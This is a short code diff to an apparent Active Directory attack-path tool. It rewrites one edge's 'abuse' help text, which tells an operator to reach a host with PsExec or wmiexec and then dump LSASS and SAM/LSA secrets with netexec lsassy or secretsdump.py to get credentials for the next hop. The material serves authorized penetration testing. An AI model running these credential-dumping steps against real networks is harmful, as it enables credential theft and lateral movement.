@@ -46,8 +46,8 @@ EDGE_INFO: dict[str, EdgeInfo] = {
         abuse="RDP/PSRemote/PsExec/wmiexec onto {target} as {source} and "
               "you have SYSTEM-equivalent control: dump LSASS "
               "(nxc smb <target> -u USER -p PASS -M lsassy, or "
-              "secretsdump.py), or just add yourself to local admins is "
-              "already done.",
+              "secretsdump.py -sam/-lsa) to pull cached credentials and "
+              "local hashes for the next hop.",
         noisy=False,
         cost=1,
     ),
